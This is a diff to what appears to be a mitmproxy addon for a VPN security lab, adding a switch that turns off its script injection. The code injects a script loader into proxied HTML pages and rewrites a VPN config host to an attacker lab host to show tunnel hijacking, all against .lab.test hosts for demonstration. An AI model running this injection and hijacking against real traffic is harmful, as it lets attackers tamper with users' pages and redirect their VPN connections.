@@ -11,6 +11,9 @@
       vpn.lab.test to attacker.lab.test (tunnel hijack demo).
     - LAB_ATTACKER=1: log each request as the attacker proxy and add the
       X-VPNLab-Attacker: 1 header (used by run_proxy.sh attacker-start).
+    - LAB_NOINJECT=1: skip the script injection (clean captures); every
+      other manipulation (ad-block, redirect rewrite, header marking)
+      stays active.
 """
 
 from __future__ import annotations
@@ -21,6 +24,7 @@ import mitmproxy.http
 
 HIJACK = os.environ.get("LAB_HIJACK") == "1"
 ATTACKER = os.environ.get("LAB_ATTACKER") == "1"
+NOINJECT = os.environ.get("LAB_NOINJECT") == "1"
 CONFIG_REWRITE_FROM = '"vpn.lab.test"'
 CONFIG_REWRITE_TO = '"attacker.lab.test"'
 
@@ -98,16 +102,16 @@ def response(flow: mitmproxy.http.HTTPFlow) -> None:
     if "VPNLAB-ADS" in text:
         text = BLOCKED_PAGE
 
-    script_src = (f"//{flow.request.host}:{flow.request.port}/injected.js")
-    injection = (
-        "<script src=\"" + script_src + "\"></script>"
-        "<script>/* " + INJECT_MARKER + " */</script>"
-    )
-
-    if "</body>" in text:
-        text = text.replace("</body>", injection + "</body>", 1)
-    else:
-        # Fallback for pages without a closing <body>: append so the
-        # injection never silently no-ops.
-        text += injection
+    if not NOINJECT:
+        script_src = (f"//{flow.request.host}:{flow.request.port}/injected.js")
+        injection = (
+            "<script src=\"" + script_src + "\"></script>"
+            "<script>/* " + INJECT_MARKER + " */</script>"
+        )
+        if "</body>" in text:
+            text = text.replace("</body>", injection + "</body>", 1)
+        else:
+            # Fallback for pages without a closing <body>: append so the
+            # injection never silently no-ops.
+            text += injection
     flow.response.set_text(text)
